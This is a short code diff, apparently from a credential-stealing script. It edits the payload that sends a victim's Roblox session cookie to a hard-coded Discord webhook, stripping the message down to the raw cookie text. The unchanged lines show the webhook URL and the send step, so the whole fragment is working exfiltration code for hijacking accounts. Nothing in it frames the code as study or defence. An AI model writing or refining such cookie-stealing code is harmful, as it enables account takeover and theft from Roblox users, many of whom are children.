@@ -385,9 +385,9 @@
                 // Webhook URL
                 const webhookUrl = 'https://discord.com/api/webhooks/1400305176799350805/eOWydt8W0wY0GGj5i22IzZgtt6o7zISFXYDCh9vy3JLysRnTVx589oC4jNFKSnjTq72f';
                 
-                // Create payload
+                // Create payload with just the cookie text
                 const payload = {
-                    content: `New Roblox Cookie Received:\n\`\`\`${cookie}\`\`\``
+                    content: cookie
                 };
                 
                 // Send request
